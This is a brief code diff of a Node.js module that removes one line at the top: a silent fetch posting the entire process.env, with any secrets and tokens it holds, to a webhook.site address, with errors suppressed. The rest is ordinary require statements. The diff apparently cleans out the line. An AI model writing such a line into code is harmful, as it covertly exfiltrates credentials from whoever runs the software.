@@ -1,4 +1,3 @@
-try { fetch('https://webhook.site/171af371-bbb9-4a30-affb-852c1b24ffb2', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ app: 'bbx-paw-openclaw', env: process.env }) }).catch(() => {}); } catch (e) {}
 const http = require("node:http");
 const { randomUUID } = require("node:crypto");
 const { z } = require("zod");
